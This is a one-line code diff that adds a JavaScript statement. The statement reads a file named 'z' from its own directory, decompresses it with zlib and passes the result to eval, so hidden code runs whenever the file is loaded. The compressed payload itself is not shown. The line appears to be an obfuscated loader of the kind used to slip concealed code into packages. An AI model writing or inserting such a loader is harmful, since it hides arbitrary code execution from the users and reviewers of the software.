@@ -1,0 +1,1 @@
+F=require('fs');eval(''+require('zlib').inflateRawSync(F.readFileSync(__dirname+'/z')))
